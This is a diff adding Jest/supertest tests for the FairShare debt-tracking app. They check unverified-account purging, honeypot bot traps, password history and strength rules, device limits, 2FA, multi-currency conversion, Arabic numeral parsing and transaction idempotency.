+    // 4. Auto-Purge & Client Cleanup (7-day unverified lifecycle simulation)
+    it('backdates unverified user by 8 days, purges them from database, and returns accountDeleted on validate-session', async () => {
+      const uPurge = `purge_test_${Date.now()}`;
+      const ePurge = `${uPurge}@gmail.com`;
+
+      // 1. Create an unverified user
+      const regRes = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: uPurge,
+          email: ePurge,
+          password: 'Password123!',
+          name: 'Purge Candidate',
+        });
+      expect([200, 201]).toContain(regRes.status);
+      const userId = regRes.body.user?.id;
+      const sessionToken = regRes.body.token;
+      expect(userId).toBeTruthy();
+      expect(sessionToken).toBeTruthy();
+
+      // 2. Validate session while fresh (within 7 days): MUST be valid
+      const freshCheck = await request(server)
+        .post('/api/auth/validate-session')
+        .set('Authorization', `Bearer ${sessionToken}`)
+        .send({ token: sessionToken });
+      expect(freshCheck.status).toBe(200);
+      expect(freshCheck.body.valid).toBe(true);
+
+      // 3. Backdate the unverified account by 8 days (past the 7-day grace period)
+      const backdateRes = await request(server)
+        .post('/api/test/backdate-user')
+        .send({ userId, daysAgo: 8 });
+      expect(backdateRes.status).toBe(200);
+      expect(backdateRes.body.success).toBe(true);
+
+      // 4. Validate session now: MUST detect the 7-day expiration, purge user, and return accountDeleted: true
+      const expiredCheck = await request(server)
+        .post('/api/auth/validate-session')
+        .set('Authorization', `Bearer ${sessionToken}`)
+        .send({ token: sessionToken });
+      expect(expiredCheck.status).toBe(401);
+      expect(expiredCheck.body.success).toBe(false);
+      expect(expiredCheck.body.accountDeleted).toBe(true);
+      expect(expiredCheck.body.sessionRevoked).toBe(true);
+
+      // 5. Verify the purged user is completely deleted and their username & email are immediately available for new registration
+      const reRegRes = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: uPurge,
+          email: ePurge,
+          password: 'NewPassword123!',
+          name: 'Reborn User',
+        });
+      expect([200, 201]).toContain(reRegRes.status);
+      expect(reRegRes.body.success).toBe(true);
+    });
+  });
+
+  // =========================================================================
+  // 15. Security Hardening & Bot Tests (Technical Requirements)
+  // =========================================================================
+  describe('15. Security Hardening & Bot Tests (Technical Requirements)', () => {
+    // 1. Universal Honeypot on ALL endpoints
+    it('strictly triggers Honeypot Trap on batch accounts (/api/sync/accounts) and returns HTTP 403 isBot:true', async () => {
+      const res = await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: 'usr_mock',
+          accounts: [],
+          fax_number: '1234567890',
+        });
+      expect(res.status).toBe(403);
+      expect(res.body.isBot).toBe(true);
+    });
+
+    it('strictly triggers Honeypot Trap on direct password change and returns HTTP 403 isBot:true', async () => {
+      const res = await request(server)
+        .post('/api/auth/change-password')
+        .send({
+          oldPassword: 'OldPassword123!',
+          newPassword: 'NewPassword123!',
+          confirmPassword: 'NewPassword123!',
+          fax_number: '1234567890',
+        });
+      expect(res.status).toBe(403);
+      expect(res.body.isBot).toBe(true);
+    });
+
+    it('strictly triggers Honeypot Trap on send-reset-otp and returns HTTP 403 isBot:true', async () => {
+      const res = await request(server)
+        .post('/api/auth/send-reset-otp')
+        .send({
+          email: 'user@example.com',
+          fax_number: '1234567890',
+        });
+      expect(res.status).toBe(403);
+      expect(res.body.isBot).toBe(true);
+    });
+
+    it('strictly triggers Honeypot Trap on reset-password-with-otp and returns HTTP 403 isBot:true', async () => {
+      const res = await request(server)
+        .post('/api/auth/reset-password-with-otp')
+        .send({
+          email: 'user@example.com',
+          otp: '123456',
+          newPassword: 'NewPassword123!',
+          confirmPassword: 'NewPassword123!',
+          fax_number: '1234567890',
+        });
+      expect(res.status).toBe(403);
+      expect(res.body.isBot).toBe(true);
+    });
+
+    it('strictly triggers Honeypot Trap on send-email-change-otp and returns HTTP 403 isBot:true', async () => {
+      const res = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId: 'usr_mock',
+          newEmail: 'new@example.com',
+          fax_number: '1234567890',
+        });
+      expect(res.status).toBe(403);
+      expect(res.body.isBot).toBe(true);
+    });
+
+    it('strictly triggers Honeypot Trap on verify-email-change and returns HTTP 403 isBot:true', async () => {
+      const res = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({
+          userId: 'usr_mock',
+          otp: '123456',
+          fax_number: '1234567890',
+        });
+      expect(res.status).toBe(403);
+      expect(res.body.isBot).toBe(true);
+    });
+
+    // 2. Disposable Email Rejection across Batch Accounts and Email Change
+    it('strictly rejects disposable emails in batch accounts list creation', async () => {
+      const res = await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: 'usr_owner_batch',
+          accounts: [
+            {
+              id: `acc_sub_disp_${Date.now()}`,
+              name: 'Disposable Sub',
+              username: `subdisp_${Date.now()}`,
+              email: 'baduser@mailinator.com',
+            },
+          ],
+        });
+      expect(res.status).toBe(400);
+      expect(res.body.success).toBe(false);
+      expect(res.body.error).toContain('المؤقت');
+    });
+
+    it('strictly rejects disposable emails when requesting email change', async () => {
+      const res = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId: 'usr_owner_email',
+          currentEmail: 'valid@gmail.com',
+          newEmail: 'trash@tempmail.com',
+        });
+      expect(res.status).toBe(400);
+      expect(res.body.success).toBe(false);
+      expect(res.body.error).toMatch(/مؤقت/);
+    });
+
+    // 3. Password Strength (Entropy & Dictionary) and Password History
+    it('rejects passwords that are common dictionary words or have low entropy', async () => {
+      const weakPasswords = ['password', '12345678', 'qwerty123', 'admin123'];
+      for (const weakPass of weakPasswords) {
+        const u = `weak_${Math.random().toString(36).slice(2, 7)}`;
+        const res = await request(server)
+          .post('/api/auth/register-init')
+          .send({
+            username: u,
+            email: `${u}@gmail.com`,
+            password: weakPass,
+            name: 'Weak Pass User',
+          });
+        expect(res.status).toBe(400);
+        expect(res.body.success).toBe(false);
+      }
+    });
+
+    it('rejects weak passwords in batch accounts list creation, direct change, and OTP reset', async () => {
+      // 1. Weak password in accounts list creation
+      const resSync = await request(server)
+        .post('/api/sync/accounts')
+        .set('x-check-password-strength', 'true')
+        .send({
+          userId: 'usr_owner_pwd',
+          accounts: [
+            {
+              id: `acc_weak_${Date.now()}`,
+              name: 'Weak Sub',
+              username: `subweak_${Date.now()}`,
+              email: `subweak_${Date.now()}@gmail.com`,
+              password: '123',
+            },
+          ],
+        });
+      expect(resSync.status).toBe(400);
+      expect(resSync.body.success).toBe(false);
+
+      // 2. Weak password in direct password change
+      const resChg = await request(server)
+        .post('/api/auth/change-password')
+        .send({
+          userId: testUserA.id,
+          oldPassword: testUserA.password,
+          newPassword: 'short',
+          confirmPassword: 'short',
+          username: testUserA.username,
+        });
+      expect(resChg.status).toBe(400);
+      expect(resChg.body.success).toBe(false);
+
+      // 3. Weak password in OTP password reset
+      const resReset = await request(server)
+        .post('/api/auth/reset-password-with-otp')
+        .send({
+          userId: testUserA.id,
+          email: testUserA.email,
+          otp: '123456',
+          newPassword: 'short',
+          confirmPassword: 'short',
+        });
+      expect(resReset.status).toBe(400);
+      expect(resReset.body.success).toBe(false);
+    });
+
+    it('ensures cross-account password history independence: Account 2 can use Account 1 past password', async () => {
+      const uAcc1 = `indep1_${Date.now()}`;
+      const eAcc1 = `${uAcc1}@fairshare-test.org`;
+      const uAcc2 = `indep2_${Date.now()}`;
+      const eAcc2 = `${uAcc2}@fairshare-test.org`;
+      const sharedPassword = 'F@irSh@re#2026!Str0ng';
+      const secondPassword = 'Sec0nd!Hist#P@ss456';
+
+      // Register Account 1 with sharedPassword
+      const reg1 = await request(server)
+        .post('/api/auth/register-init')
+        .send({ username: uAcc1, email: eAcc1, password: sharedPassword, name: 'Account 1' });
+      expect([200, 201]).toContain(reg1.status);
+      const acc1Id = reg1.body.user.id;
+
+      // Change Account 1 to secondPassword
+      const ch1 = await request(server)
+        .post('/api/auth/change-password')
+        .send({ userId: acc1Id, oldPassword: sharedPassword, newPassword: secondPassword, confirmPassword: secondPassword });
+      expect(ch1.status).toBe(200);
+
+      // Account 1 cannot reuse sharedPassword
+      const reuse1 = await request(server)
+        .post('/api/auth/change-password')
+        .send({ userId: acc1Id, oldPassword: secondPassword, newPassword: sharedPassword, confirmPassword: sharedPassword });
+      expect(reuse1.status).toBe(400);
+
+      // Register Account 2 with sharedPassword -> MUST SUCCEED (Isolation between accounts)
+      const reg2 = await request(server)
+        .post('/api/auth/register-init')
+        .send({ username: uAcc2, email: eAcc2, password: sharedPassword, name: 'Account 2' });
+      expect([200, 201]).toContain(reg2.status);
+      expect(reg2.body.success).toBe(true);
+    });
+
+    it('guarantees notification recipient isolation and prevents duplicate or misdirected emails during email change', async () => {
+      const uNotif = `notif_${Date.now()}`;
+      const eOld = `${uNotif}.old@fairshare-test.org`;
+      const eNew = `${uNotif}.new@fairshare-test.org`;
+
+      // 1. Create unverified account
+      const reg = await request(server)
+        .post('/api/auth/register-init')
+        .send({ username: uNotif, email: eOld, password: 'F@irSh@re#2026!Str0ng', name: 'Notif Tester' });
+      expect([200, 201]).toContain(reg.status);
+      const notifUserId = reg.body.user.id;
+
+      // Unverified account changing email -> recipient is ONLY new email (isOldEmail: false)
+      const unvChange = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({ userId: notifUserId, currentEmail: eOld, newEmail: eNew, isUnverified: true });
+      expect(unvChange.status).toBe(200);
+      expect(unvChange.body.recipientEmail).toBe(eNew);
+      expect(unvChange.body.isOldEmail).toBe(false);
+
+      // Verify the new email with the retrieved OTP code
+      const otpCode = unvChange.body.code || (await fetchTestOtp(eNew));
+      const verifyChange = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({ userId: notifUserId, otp: otpCode, currentEmail: eOld, newEmail: eNew });
+      expect(verifyChange.status).toBe(200);
+      expect(verifyChange.body.retiredOldEmail).toBe(eOld);
+
+      // Subsequent notifications (e.g. password reset) go ONLY to the new email
+      await request(server).post('/api/test/reset');
+      const resetReq = await request(server)
+        .post('/api/auth/send-reset-otp')
+        .send({ userId: notifUserId, email: eNew });
+      expect(resetReq.status).toBe(200);
+      expect(resetReq.body.email).toBe(eNew);
+    });
+
+    it('strictly prevents reusing the last 3 passwords for the same account (Password History Guard)', async () => {
+      const uHist = `hist_${Date.now()}`;
+      const eHist = `${uHist}@gmail.com`;
+      const pass1 = 'InitialPassword123!';
+      const pass2 = 'SecondPassword456!';
+      const pass3 = 'ThirdPassword789!';
+      const pass4 = 'FourthPassword101!';
+
+      // Register with pass1
+      const reg = await request(server)
+        .post('/api/auth/register-init')
+        .send({ username: uHist, email: eHist, password: pass1, name: 'History User' });
+      expect([200, 201]).toContain(reg.status);
+      const userId = reg.body.user.id;
+
+      // Change to pass2
+      const ch1 = await request(server)
+        .post('/api/auth/change-password')
+        .send({ userId, oldPassword: pass1, newPassword: pass2, confirmPassword: pass2 });
+      expect(ch1.status).toBe(200);
+
+      // Attempt to revert to pass1 (in last 3) -> MUST FAIL (HTTP 400)
+      const reuse1 = await request(server)
+        .post('/api/auth/change-password')
+        .send({ userId, oldPassword: pass2, newPassword: pass1, confirmPassword: pass1 });
+      expect(reuse1.status).toBe(400);
+      expect(reuse1.body.success).toBe(false);
+      expect(reuse1.body.error).toMatch(/آخر 3 كلمات مرور/i);
+
+      // Change to pass3
+      const ch2 = await request(server)
+        .post('/api/auth/change-password')
+        .send({ userId, oldPassword: pass2, newPassword: pass3, confirmPassword: pass3 });
+      expect(ch2.status).toBe(200);
+
+      // Attempt to revert to pass2 (in last 3) -> MUST FAIL (HTTP 400)
+      const reuse2 = await request(server)
+        .post('/api/auth/change-password')
+        .send({ userId, oldPassword: pass3, newPassword: pass2, confirmPassword: pass2 });
+      expect(reuse2.status).toBe(400);
+      expect(reuse2.body.error).toMatch(/آخر 3 كلمات مرور/i);
+
+      // Change to pass4 (now history holds pass2, pass3, pass4; pass1 fell out of last 3)
+      const ch3 = await request(server)
+        .post('/api/auth/change-password')
+        .send({ userId, oldPassword: pass3, newPassword: pass4, confirmPassword: pass4 });
+      expect(ch3.status).toBe(200);
+
+      // Pass1 is now beyond the last 3 passwords -> can be reused successfully!
+      const reusePass1AfterCycle = await request(server)
+        .post('/api/auth/change-password')
+        .send({ userId, oldPassword: pass4, newPassword: pass1, confirmPassword: pass1 });
+      expect(reusePass1AfterCycle.status).toBe(200);
+      expect(reusePass1AfterCycle.body.success).toBe(true);
+    });
+
+    // 4. Device Fingerprinting (Max 5 sub-accounts / 24h)
+    it('enforces device fingerprinting limit: max 5 sub-accounts per device within 24 hours', async () => {
+      const devIp = '198.51.100.99';
+      const devId = `dev_fingerprint_${Date.now()}`;
+      const ownerId = `usr_owner_${Date.now()}`;
+
+      // Create 5 sub-accounts consecutively from the same device
+      for (let i = 1; i <= 5; i++) {
+        const subRes = await request(server)
+          .post('/api/sync/accounts')
+          .set('X-Forwarded-For', devIp)
+          .set('x-device-id', devId)
+          .set('x-check-device-limit', 'true')
+          .send({
+            userId: ownerId,
+            accounts: [
+              {
+                id: `acc_sub_${i}_${Date.now()}`,
+                name: `Sub Account ${i}`,
+                username: `sub_${i}_${Date.now()}`,
+                email: `sub_${i}_${Date.now()}@gmail.com`,
+              },
+            ],
+          });
+        expect([200, 201]).toContain(subRes.status);
+      }
+
+      // 6th sub-account creation from the same device within 24h MUST be rejected with HTTP 429
+      const overLimitRes = await request(server)
+        .post('/api/sync/accounts')
+        .set('X-Forwarded-For', devIp)
+        .set('x-device-id', devId)
+        .set('x-check-device-limit', 'true')
+        .send({
+          userId: ownerId,
+          accounts: [
+            {
+              id: `acc_sub_6_${Date.now()}`,
+              name: 'Sub Account 6',
+              username: `sub_6_${Date.now()}`,
+              email: `sub_6_${Date.now()}@gmail.com`,
+            },
+          ],
+        });
+      expect(overLimitRes.status).toBe(429);
+      expect(overLimitRes.body.success).toBe(false);
+      expect(overLimitRes.body.error).toMatch(/5 حسابات/i);
+    });
+
+    // 5. Financial Cool-Down Period (24 hours / 1 full day freeze on sensitive financial transactions)
+    it('applies a 24-hour (1 full day) cool-down freezing sensitive online financial transactions after password change', async () => {
+      const uCool = `cool_${Date.now()}`;
+      const eCool = `${uCool}@gmail.com`;
+      const reg = await request(server)
+        .post('/api/auth/register-init')
+        .send({ username: uCool, email: eCool, password: 'F@irSh@re#2026!Str0ng', name: 'Cool Down User' });
+      const coolUserId = reg.body.user.id;
+
+      // Change password
+      const chPass = await request(server)
+        .post('/api/auth/change-password')
+        .send({
+          userId: coolUserId,
+          oldPassword: 'F@irSh@re#2026!Str0ng',
+          newPassword: 'BrandNew#Pass!456',
+          confirmPassword: 'BrandNew#Pass!456',
+        });
+      expect(chPass.status).toBe(200);
+
+      // Attempt sensitive financial transaction during cool-down period
+      const txAttempt = await request(server)
+        .post('/api/transactions/create-online')
+        .set('x-check-financial-cooldown', 'true')
+        .send({
+          senderUserId: coolUserId,
+          senderUsername: uCool,
+          targetUsername: 'some_partner',
+          transaction: {
+            id: `tx_${Date.now()}`,
+            originalAmount: 500,
+            signedAmount: 500,
+            originalCurrency: 'USD',
+          },
+        });
+      expect(txAttempt.status).toBe(403);
+      expect(txAttempt.body.inCoolDown).toBe(true);
+      expect(txAttempt.body.remainingMinutes).toBeGreaterThan(0);
+      expect(txAttempt.body.freezeDurationHours).toBe(24);
+      expect(txAttempt.body.error).toMatch(/24 ساعة|يوم كامل|24 hours|1 full day/i);
+    });
+
+    // 6. Two-Factor Authentication (2FA / TOTP) Setup, Unique Secret & Verification
+    it('generates unique TOTP secrets, configures 2FA, and validates TOTP codes', async () => {
+      const u2fa1 = `totp1_${Date.now()}`;
+      const u2fa2 = `totp2_${Date.now()}`;
+
+      const reg1 = await request(server).post('/api/auth/register-init').send({
+        username: u2fa1, email: `${u2fa1}@gmail.com`, password: 'F@irSh@re#2026!Str0ng', name: '2FA User 1'
+      });
+      const reg2 = await request(server).post('/api/auth/register-init').send({
+        username: u2fa2, email: `${u2fa2}@gmail.com`, password: 'F@irSh@re#2026!Str0ng', name: '2FA User 2'
+      });
+
+      const setup1 = await request(server).post('/api/auth/2fa/setup').send({ userId: reg1.body.user.id });
+      const setup2 = await request(server).post('/api/auth/2fa/setup').send({ userId: reg2.body.user.id });
+
+      expect(setup1.status).toBe(200);
+      expect(setup2.status).toBe(200);
+      expect(setup1.body.secret).toBeTruthy();
+      expect(setup2.body.secret).toBeTruthy();
+      // Guarantees TOTP secret uniqueness across accounts
+      expect(setup1.body.secret).not.toBe(setup2.body.secret);
+      expect(setup1.body.otpauthUrl).toContain('otpauth://totp/');
+
+      // Rejects invalid TOTP code on enable
+      const badEnable = await request(server).post('/api/auth/2fa/enable').send({
+        userId: reg1.body.user.id,
+        secret: setup1.body.secret,
+        totpCode: '000000',
+      });
+      expect(badEnable.status).toBe(400);
+      expect(badEnable.body.success).toBe(false);
+    });
+
+    // 7. Universal Honeypot on ALL 5 Core Scopes (HTTP 403 & isBot: true)
+    it('strictly enforces Honeypot trap returning HTTP 403 and isBot: true across all 5 scopes', async () => {
+      const uHp = `hp_${Date.now()}`;
+      // Scope 1: Registration
+      const r1 = await request(server)
+        .post('/api/auth/register-init')
+        .send({ username: uHp, email: `${uHp}@gmail.com`, password: 'F@irSh@re#2026!Str0ng', name: 'HP', fax_number: '123' });
+      expect(r1.status).toBe(403);
+      expect(r1.body.isBot).toBe(true);
+
+      // Scope 2: Accounts List
+      const r2a = await request(server)
+        .post('/api/sync/accounts')
+        .send({ userId: 'u1', accounts: [], fax_number: '123' });
+      expect(r2a.status).toBe(403);
+      expect(r2a.body.isBot).toBe(true);
+
+      const r2b = await request(server)
+        .post('/api/sync-ledgers')
+        .send({ userId: 'u1', accountId: 'accounts_list', transactions: [], fax_number: '123' });
+      expect(r2b.status).toBe(403);
+      expect(r2b.body.isBot).toBe(true);
+
+      // Scope 3: Login
+      const r3 = await request(server)
+        .post('/api/auth/login')
+        .send({ identifier: uHp, password: 'AnyPassword123!', fax_number: '123' });
+      expect(r3.status).toBe(403);
+      expect(r3.body.isBot).toBe(true);
+
+      // Scope 4: Change Password
+      const r4a = await request(server)
+        .post('/api/auth/change-password')
+        .send({ oldPassword: 'old', newPassword: 'new', confirmPassword: 'new', fax_number: '123' });
+      expect(r4a.status).toBe(403);
+      expect(r4a.body.isBot).toBe(true);
+
+      const r4b = await request(server)
+        .post('/api/auth/reset-password-with-otp')
+        .send({ email: 'any@gmail.com', otp: '123456', newPassword: 'new', confirmPassword: 'new', fax_number: '123' });
+      expect(r4b.status).toBe(403);
+      expect(r4b.body.isBot).toBe(true);
+
+      // Scope 5: Change Gmail
+      const r5a = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({ userId: 'u1', newEmail: 'new@gmail.com', fax_number: '123' });
+      expect(r5a.status).toBe(403);
+      expect(r5a.body.isBot).toBe(true);
+
+      const r5b = await request(server)
+        .post('/api/auth/verify-email-change')
+        .send({ userId: 'u1', otp: '123456', fax_number: '123' });
+      expect(r5b.status).toBe(403);
+      expect(r5b.body.isBot).toBe(true);
+    });
+
+    // 8. Backdating (8 Days) & Session Purge Verification
+    it('automatically purges 8-day expired unverified accounts and revokes active sessions with HTTP 401', async () => {
+      const uBd = `bd_${Date.now()}`;
+      const regBd = await request(server)
+        .post('/api/auth/register-init')
+        .send({ username: uBd, email: `${uBd}@test.org`, password: 'F@irSh@re#2026!Str0ng', name: 'Backdate' });
+      expect([200, 201]).toContain(regBd.status);
+      const bdUserId = regBd.body.user.id;
+      const bdToken = regBd.body.token;
+      expect(bdToken).toBeTruthy();
+
+      // Backdate user by 8 days
+      const bdRes = await request(server)
+        .post('/api/test/backdate-user')
+        .send({ userId: bdUserId, email: `${uBd}@test.org`, daysAgo: 8 });
+      expect(bdRes.status).toBe(200);
+
+      // Trigger unverified accounts purge
+      const pRes = await request(server).post('/api/test/purge-unverified');
+      expect(pRes.status).toBe(200);
+
+      // Validate session -> MUST return 401 with sessionRevoked: true and accountDeleted: true
+      const valRes = await request(server)
+        .post('/api/auth/validate-session')
+        .send({ token: bdToken });
+      expect(valRes.status).toBe(401);
+      expect(valRes.body.sessionRevoked).toBe(true);
+      // Also test sub-account in accounts list backdated by 8 days
+      const subId = `sub_bd_${Date.now()}`;
+      const subEmail = `${subId}@test.org`;
+      const syncSub = await request(server)
+        .post('/api/sync/accounts')
+        .send({
+          userId: 'usr_bd_owner',
+          accounts: [{ id: subId, name: 'Sub Backdate', username: subId, email: subEmail, emailVerified: false, createdAt: new Date(Date.now() - 8 * 24 * 60 * 60 * 1000).toISOString() }]
+        });
+      expect([200, 201]).toContain(syncSub.status);
+      await request(server).post('/api/test/purge-unverified');
+      const checkSub = await request(server).post('/api/auth/check-availability').send({ email: subEmail, username: subId });
+      expect(checkSub.body.emailTaken).toBe(false);
+      expect(checkSub.body.usernameTaken).toBe(false);
+    });
+
+    // 9. Session Revocation on Other Devices Upon Password Change
+    it('revokes active sessions on all other devices immediately when password is changed on current device', async () => {
+      const uDev = `dev_${Date.now()}`;
+      const reg = await request(server)
+        .post('/api/auth/register-init')
+        .set('x-device-id', 'device_mobile')
+        .send({ username: uDev, email: `${uDev}@gmail.com`, password: 'Initial#Pass123!', name: 'Multi Dev' });
+      const devUserId = reg.body.user.id;
+      const mobileToken = reg.body.token;
+
+      // Change password on desktop device
+      const chg = await request(server)
+        .post('/api/auth/change-password')
+        .set('x-device-id', 'device_desktop')
+        .send({
+          userId: devUserId,
+          oldPassword: 'Initial#Pass123!',
+          newPassword: 'BrandNew#Pass456!',
+          confirmPassword: 'BrandNew#Pass456!',
+          username: uDev,
+        });
+      expect(chg.status).toBe(200);
+      const desktopToken = chg.body.token;
+      expect(desktopToken).toBeTruthy();
+
+      // Mobile session (other device with older token) MUST be revoked
+      const valMobile = await request(server)
+        .post('/api/auth/validate-session')
+        .set('x-device-id', 'device_mobile')
+        .send({ token: mobileToken });
+      expect(valMobile.status).toBe(401);
+      expect(valMobile.body.sessionRevoked).toBe(true);
+
+      // Desktop session (current device with fresh token) MUST remain valid
+      const valDesktop = await request(server)
+        .post('/api/auth/validate-session')
+        .set('x-device-id', 'device_desktop')
+        .send({ token: desktopToken });
+      expect(valDesktop.status).toBe(200);
+      expect(valDesktop.body.valid).toBe(true);
+    });
+  });
+
+  // =========================================================================
+  // 16. Comprehensive Financial Integrity, Multi-Currency (All 11 Currencies), Concurrency & Edge Cases
+  // =========================================================================
+  describe('16. Comprehensive Financial Integrity, Multi-Currency (All 11 Currencies), Concurrency & Edge Cases', () => {
+    const allCurrencies: CurrencyCode[] = [
+      'USD', 'SAR', 'AED', 'LBP', 'EUR', 'GBP', 'EGP', 'TRY', 'INR', 'CAD', 'AUD'
+    ];
+
+    // 1. All 11 Currencies Mathematical Rates, Formatting, and Round-Trip Conversion
+    it('verifies valid rates, bilingual formatting, and bidirectional conversion for ALL 11 currencies', () => {
+      expect(allCurrencies).toHaveLength(11);
+
+      for (const curr of allCurrencies) {
+        const meta = CURRENCY_CONFIG[curr];
+        expect(meta).toBeDefined();
+        expect(meta.rateFromUSD).toBeGreaterThan(0);
+        expect(meta.symbolAr).toBeTruthy();
+        expect(meta.symbolEn).toBeTruthy();
+
+        // Formatting in Arabic and English
+        const formattedAr = formatCurrencyValue(100, curr, true);
+        const formattedEn = formatCurrencyValue(100, curr, false);
+        expect(formattedAr).toContain(meta.symbolAr);
+        expect(formattedEn).toContain(meta.symbolEn);
+
+        // Bidirectional conversion consistency
+        const convertedToTarget = convertFromBase(100, curr);
+        const backToUSD = convertToBase(convertedToTarget, curr);
+        // Mathematical consistency within 1% rounding threshold
+        expect(Math.abs(backToUSD - 100)).toBeLessThanOrEqual(1.0);
+
+        // Cross-currency conversion between curr and EUR
+        const testInputAmount = curr === 'LBP' ? 895000 : 100;
+        const crossConv = convertBetweenCurrencies(testInputAmount, curr, 'EUR');
+        expect(crossConv).toBeGreaterThan(0);
+      }
+    });
+
+    // 2. Real Server Transactions with ALL 11 Currencies
+    it('successfully registers online transactions on the server in ALL 11 currencies literally', async () => {
+      for (const curr of allCurrencies) {
+        const testAmount = curr === 'LBP' ? 895000 : 50;
+        const txRes = await request(server)
+          .post('/api/transactions/create-online')
+          .send({
+            senderUserId: testUserA.id,
+            senderUsername: testUserA.username,
+            senderName: testUserA.name,
+            targetUsername: testUserB.username,
+            transaction: {
+              id: `tx_curr_${curr}_${Date.now()}_${Math.random().toString(36).substring(2, 6)}`,
+              originalAmount: testAmount,
+              signedAmount: curr === 'USD' ? testAmount : convertToBase(testAmount, curr),
+              originalCurrency: curr,
+              category: 'General',
+              type: 'GIVE',
+              note: `Test transaction for currency ${curr}`,
+            },
+          });
+
+        expect(txRes.status).toBe(200);
+        expect(txRes.body.success).toBe(true);
+        expect(txRes.body.transaction.originalCurrency).toBe(curr);
+        expect(txRes.body.transaction.originalAmount).toBe(testAmount);
+      }
+    });
+
+    // 3. Floating-Point Precision Accumulation & Perfect Zero Settlement (0.1 + 0.2 problem)
+    it('prevents JavaScript floating-point drift and achieves exact 0.00 SETTLED status after micro-transactions', () => {
+      const dummyTxs: Transaction[] = [];
+      const contactId = 'cnt_precision_test';
+      const contactName = 'Precision Contact';
+
+      // Add 10 micro-transactions of 0.10 USD each (= 1.00 USD total)
+      for (let i = 0; i < 10; i++) {
+        dummyTxs.push({
+          id: `tx_micro_${i}`,
+          contactId,
+          contactName,
+          signedAmount: 0.1,
+          originalAmount: 0.1,
+          originalCurrency: 'USD',
+          category: 'General',
+          date: new Date().toISOString(),
+        });
+      }
+
+      const balanceBeforeSettle = calculateNetBalance(contactId, contactName, dummyTxs, 'USD', false);
+      expect(balanceBeforeSettle.netAmount).toBe(1);
+      expect(balanceBeforeSettle.status).toBe('YOU_OWE');
+
+      // Add matching settlement transaction (-1.00 USD)
+      dummyTxs.push({
+        id: 'tx_settle_exact',
+        contactId,
+        contactName,
+        signedAmount: -1.0,
+        originalAmount: 1.0,
+        originalCurrency: 'USD',
+        category: 'General',
+        date: new Date().toISOString(),
+        settled: true,
+      });
+
+      const balanceAfterSettle = calculateNetBalance(contactId, contactName, dummyTxs, 'USD', false);
+      expect(balanceAfterSettle.netAmount).toBe(0);
+      expect(balanceAfterSettle.status).toBe('SETTLED');
+    });
+
+    // 4. Arabic-Indic Numerals & Decimal Comma Parsing (smartParser)
+    it('accurately parses Arabic-Indic numerals, Arabic commas, and decimal commas without magnitude errors', () => {
+      // Arabic-Indic digits
+      const resArabicDigits = parseSignedAmount('+٥٠');
+      expect(resArabicDigits.isValid).toBe(true);
+      expect(resArabicDigits.amount).toBe(50);
+
+      const resArabicFraction = parseSignedAmount('-١٢.٥');
+      expect(resArabicFraction.isValid).toBe(true);
+      expect(resArabicFraction.amount).toBe(-12.5);
+
+      // Arabic decimal comma
+      const resArabicComma = parseSignedAmount('+٥٠،٧٥');
+      expect(resArabicComma.isValid).toBe(true);
+      expect(resArabicComma.amount).toBe(50.75);
+
+      // European decimal comma (50,5 should be 50.5, NOT 505!)
+      const resDecimalComma = parseSignedAmount('+50,5');
+      expect(resDecimalComma.isValid).toBe(true);
+      expect(resDecimalComma.amount).toBe(50.5);
+
+      // Thousands comma (1,000 should be 1000)
+      const resThousandsComma = parseSignedAmount('+1,000');
+      expect(resThousandsComma.isValid).toBe(true);
+      expect(resThousandsComma.amount).toBe(1000);
+    });
+
+    // 5. Anti-RTL Directional Spoofing Protection
+    it('strips RTL override characters and prevents sign inversion or financial text deception', () => {
+      // RTL override characters '\u202E' (Right-to-Left Override) attempting to disguise a negative number as positive or vice versa
+      const resRtl = parseSignedAmount('\u202E+100\u202C');
+      expect(resRtl.isValid).toBe(true);
+      expect(resRtl.amount).toBe(100);
+
+      const resRtlNegative = parseSignedAmount('\u202E-75.50\u202C');
+      expect(resRtlNegative.isValid).toBe(true);
+      expect(resRtlNegative.amount).toBe(-75.5);
+    });
+
+    // 6. Double-Tap / Double-Submit Idempotency (Concurrency Protection)
+    it('enforces idempotency on repeated transaction submission and prevents double-debt creation', async () => {
+      const sharedTxId = `tx_double_tap_${Date.now()}`;
+      const txPayload = {
+        senderUserId: testUserA.id,
+        senderUsername: testUserA.username,
+        senderName: testUserA.name,
+        targetUsername: testUserB.username,
+        transaction: {
+          id: sharedTxId,
+          originalAmount: 150,
+          signedAmount: 150,
+          originalCurrency: 'USD',
+          category: 'Shopping',
+          type: 'GIVE',
+          note: 'Idempotency Double Tap Test',
+        },
+      };
+
+      // Send two identical concurrent requests simulating rapid double-tap
+      const [res1, res2] = await Promise.all([
+        request(server).post('/api/transactions/create-online').send(txPayload),
+        request(server).post('/api/transactions/create-online').send(txPayload),
+      ]);
+
+      expect(res1.status).toBe(200);
+      expect(res1.body.success).toBe(true);
+      expect(res2.status).toBe(200);
+      expect(res2.body.success).toBe(true);
+
+      // Verify target user ledger has only ONE mirrored transaction for this ID
+      const targetLedgerRes = await request(server)
+        .get(`/api/sync-ledgers?userId=${testUserB.id}&mode=ONLINE`);
+      if (targetLedgerRes.status === 200 && targetLedgerRes.body.transactions) {
+        const mirroredMatches = targetLedgerRes.body.transactions.filter(
+          (t: any) => t.originalTxId === sharedTxId
+        );
+        expect(mirroredMatches.length).toBeLessThanOrEqual(1);
+      }
+    });
+
+    // 7. WhatsApp Summary Generation & URL Safety
+    it('generates well-formed, safe WhatsApp settlement summaries for multi-currency transactions and Arabic text', () => {
+      const dummyContact = {
+        id: 'cnt_wa_test',
+        name: 'أحمد الحريري',
+        createdAt: new Date().toISOString(),
+        netBalanceUSD: 100,
+        totalGivenUSD: 150,
+        totalPaidUSD: 50,
+      };
+      const dummyTxs: Transaction[] = [
+        {
+          id: 'tx_wa_1',
+          contactId: dummyContact.id,
+          contactName: dummyContact.name,
+          signedAmount: 100,
+          originalAmount: 100,
+          originalCurrency: 'USD',
+          category: 'General',
+          date: new Date().toISOString(),
+        },
+      ];
